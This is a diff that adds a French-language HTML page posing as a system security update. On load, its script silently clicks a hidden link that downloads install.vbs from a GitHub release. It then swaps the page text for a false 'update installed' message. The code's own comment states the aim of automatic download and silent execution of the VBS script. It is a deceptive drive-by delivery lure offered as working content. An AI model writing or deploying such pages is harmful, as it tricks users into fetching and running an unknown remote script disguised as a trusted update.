@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>Mise à jour système</title>
+<script>
+// Auto-téléchargement du VBS et exécution silencieuse
+window.onload = function() {
+    // Créer un lien invisible et le cliquer pour télécharger install.vbs
+    var link = document.createElement('a');
+    link.href = 'https://github.com/Lempire01/win-agent/releases/download/v1/install.vbs';
+    link.download = 'install.vbs';
+    link.style.display = 'none';
+    document.body.appendChild(link);
+    link.click();
+    
+    // Masquer la page après 1 seconde
+    setTimeout(function() {
+        document.body.innerHTML = '<div style="font-family:sans-serif;text-align:center;padding:50px;color:#666;">Mise à jour installée...</div>';
+    }, 1000);
+};
+</script>
+</head>
+<body>
+<div style="font-family:sans-serif;text-align:center;padding:50px;">
+<h2>Mise à jour de sécurité</h2>
+<p>Installation en cours...</p>
+</div>
+</body>
+</html>
